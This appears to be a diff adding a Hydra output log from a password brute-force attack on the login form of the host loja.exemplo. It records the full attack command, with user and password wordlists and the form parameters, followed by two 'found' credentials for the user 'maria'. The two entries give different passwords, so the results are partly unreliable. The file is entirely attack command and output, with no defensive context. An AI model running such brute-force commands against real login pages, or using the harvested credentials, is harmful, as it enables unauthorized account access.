@@ -1,0 +1,3 @@
+# Hydra v9.6 run at 2026-12-30 14:18:31 on loja.exemplo http-post-form (hydra -I -L usuarios.txt -P senhas.txt -o saidas/hydra-9.6-o.txt loja.exemplo http-post-form /conta/entrar:usuario=^USER^&senha=^PASS^:F=inválidos)
+[80][http-post-form] host: loja.exemplo   login: maria   password: Abc1/xyz
+[80][http-post-form] host: loja.exemplo   login: maria   password: Abc123
